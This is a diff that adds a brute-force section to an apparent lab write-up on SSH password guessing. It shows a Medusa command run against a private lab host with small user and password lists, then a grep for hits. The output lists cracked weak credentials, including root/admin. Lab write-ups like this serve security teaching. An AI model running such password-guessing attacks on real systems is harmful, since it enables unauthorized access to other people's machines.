@@ -136,3 +136,31 @@ A password list was also created for testing:
 ```bash
 echo -e "admin\nqwerty\n123456\nWelcome123\npassword" > pass.txt
 ```
+
+### 4. Brute-Force Simulation
+
+Medusa was used to test combinations of usernames and passwords:
+
+```bash
+medusa -h 192.168.56.103 -U users.txt -P pass.txt -M ssh | tee ssh_attack.txt
+```
+
+Successful authentication attempts were identified using:
+
+```bash
+grep "SUCCESS" ssh_attack.txt
+```
+
+* Credentials successfully identified:
+    * `root` / `admin`
+    * `ssh_audit` / `qwerty`
+
+```bash
+2026-12-04 16:41:31 ACCOUNT FOUND: [ssh] Host: 192.168.56.103 User: root Password: admin [SUCCESS]
+
+2026-12-04 16:41:48 ACCOUNT FOUND: [ssh] Host: 192.168.56.103 User: ssh_audit Password: qwerty [SUCCESS]
+```
+
+![](./images/ssh-attack-result.png)
+
+The results demonstrated that predictable credentials allowed successful authentication to the SSH service, exposing an insecure configuration vulnerable to password-guessing attacks.
